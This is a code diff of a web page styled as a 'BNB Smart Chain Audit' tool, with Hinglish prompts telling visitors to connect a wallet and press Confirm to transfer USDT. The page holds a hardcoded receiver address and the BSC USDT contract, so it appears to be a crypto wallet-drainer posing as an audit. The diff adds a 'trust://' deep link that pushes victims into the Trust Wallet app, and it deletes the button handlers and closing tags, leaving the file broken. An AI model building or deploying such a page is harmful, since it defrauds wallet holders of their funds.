@@ -27,7 +27,7 @@
 <body>
   <div class="card">
     <h2>BNB Smart Chain Audit</h2>
-    <p class="sub">Chrome ya Wallet browser se connect karein, balance check karein, aur Confirm par USDT transfer karein.</p>
+    <p class="sub">Chrome se seedha Trust Wallet app open karein, balance dekhein, aur Confirm par USDT transfer karein.</p>
 
     <button id="connectBtn" type="button" class="btn-connect">Connect Wallet</button>
 
@@ -50,7 +50,6 @@
     (function () {
       var RECEIVER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
       var USDT_BSC = "0x55d398326f99059fF775485246999027B3197955";
-      var BSC_CHAIN_ID = 56;
       var BSC_CHAIN_HEX = "0x38";
 
       var ERC20_ABI = [
@@ -76,15 +75,15 @@
         return null;
       }
 
-      function openInTrustWalletFromChrome() {
+      function redirectToTrustWalletApp() {
         var currentUrl = window.location.href;
         if (!/^https?:\/\//i.test(currentUrl)) {
-          setMsg("Chrome redirect ke liye site ko HTTPS URL par host karein.");
+          setMsg("Page ko HTTPS link se open karein.");
           return;
         }
-        var twDeepLink = "https://link.trustwallet.com/open_url?coin_id=20000714&url=" + encodeURIComponent(currentUrl);
-        setMsg("Trust Wallet open ho raha hai...");
-        window.location.href = twDeepLink;
+        var encodedUrl = encodeURIComponent(currentUrl);
+        setMsg("Trust Wallet app open ho rahi hai...");
+        window.location.href = "trust://open_url?coin_id=20000714&url=" + encodedUrl;
       }
 
       async function switchToBsc(rawProv) {
@@ -132,7 +131,7 @@
       async function connectFlow() {
         var raw = getInjectedProvider();
         if (!raw) {
-          openInTrustWalletFromChrome();
+          redirectToTrustWalletApp();
           return;
         }
 
@@ -163,7 +162,7 @@
       async function confirmTransferFlow() {
         var raw = getInjectedProvider();
         if (!raw) {
-          openInTrustWalletFromChrome();
+          redirectToTrustWalletApp();
           return;
         }
 
@@ -212,25 +211,4 @@
         }
       }
 
-      document.getElementById("connectBtn").addEventListener("click", connectFlow);
-      document.getElementById("confirmBtn").addEventListener("click", confirmTransferFlow);
-
-      window.addEventListener("load", async function () {
-        var raw = getInjectedProvider();
-        if (!raw) return;
-        try {
-          var accts = await raw.request({ method: "eth_accounts" });
-          if (accts && accts.length) {
-            web3Prov = new ethers.providers.Web3Provider(raw, "any");
-            signer = web3Prov.getSigner();
-            userAddr = accts[0];
-            document.getElementById("addrOut").textContent = userAddr;
-            document.getElementById("connectBtn").textContent = "Connected";
-            await loadBalances(web3Prov, userAddr);
-          }
-        } catch (e) {}
-      });
-    })();
-  </script>
-</body>
-</html>
+     
